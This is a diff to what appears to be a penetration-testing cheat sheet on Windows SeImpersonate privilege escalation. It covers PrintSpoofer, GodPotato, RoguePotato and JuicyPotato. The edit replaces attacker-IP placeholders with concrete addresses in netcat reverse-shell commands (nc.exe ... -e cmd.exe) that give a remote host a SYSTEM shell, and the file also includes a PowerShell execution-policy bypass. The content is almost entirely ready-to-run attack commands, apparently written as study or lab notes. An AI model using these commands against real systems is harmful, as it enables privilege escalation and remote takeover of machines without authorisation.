@@ -104,7 +104,7 @@ PrintSpoofer.exe -i -c cmd
 PrintSpoofer.exe -d -c cmd
 
 # Reverse shell execution
-PrintSpoofer.exe -c "C:\tools\nc.exe <ATTACKER_IP> <PORT> -e cmd.exe"
+PrintSpoofer.exe -c "C:\tools\nc.exe 172.16.5.200 <PORT> -e cmd.exe"
 ```
 
 ### VERIFY
@@ -132,10 +132,10 @@ GodPotato.exe -cmd "C:\Windows\System32\cmd.exe /c whoami"
 
 ```cmd
 # GodPotato (Recommended for modern Windows)
-GodPotato.exe -cmd "C:\tools\nc.exe <ATTACKER_IP> <PORT> -e cmd.exe"
+GodPotato.exe -cmd "C:\tools\nc.exe 172.16.5.200 <PORT> -e cmd.exe"
 
 # RoguePotato (Legacy modern, requires OXID resolver setup)
-RoguePotato.exe -r <ATTACKER_IP> -e "C:\Windows\System32\cmd.exe" -l 9999
+RoguePotato.exe -r 172.16.5.200 -e "C:\Windows\System32\cmd.exe" -l 9999
 ```
 
 ### NEXT
@@ -167,7 +167,7 @@ Command executed as SYSTEM?
 JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c whoami" -t * -c {4991D34B-80A1-4291-83B6-3328366B9097}
 
 # Reverse shell example
-JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c C:\tools\nc.exe <ATTACKER_IP> <PORT> -e cmd.exe" -t * -c "{CLSID}"
+JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c C:\tools\nc.exe 172.16.5.200 <PORT> -e cmd.exe" -t * -c "{CLSID}"
 
 #working backup
 .\JuicyPotato.exe -l 1337 -c "{e60687f7-01a1-40aa-86ac-db1cbf673334}" -p cmd.exe -a "/c powershell -ep bypass" -t *
@@ -238,7 +238,7 @@ SEIMPERSONATE PRIVESC
 |Check Privs|`whoami /priv \| findstr "SeImpersonate"`|
 |Check OS|`systeminfo \| findstr "OS Version"`|
 |PrintSpoofer (Interactive)|`PrintSpoofer.exe -i -c cmd`|
-|PrintSpoofer (Reverse)|`PrintSpoofer.exe -c "nc.exe <IP> <PORT> -e cmd"`|
+|PrintSpoofer (Reverse)|`PrintSpoofer.exe -c "nc.exe 172.16.5.25 <PORT> -e cmd"`|
 |GodPotato|`GodPotato.exe -cmd "cmd.exe /c whoami"`|
 |JuicyPotato|`JuicyPotato.exe -l 1337 -p cmd.exe -a "/c whoami" -t * -c {CLSID}`|
 |Find CLSID|Search "JuicyPotato CLSID list" for target OS|
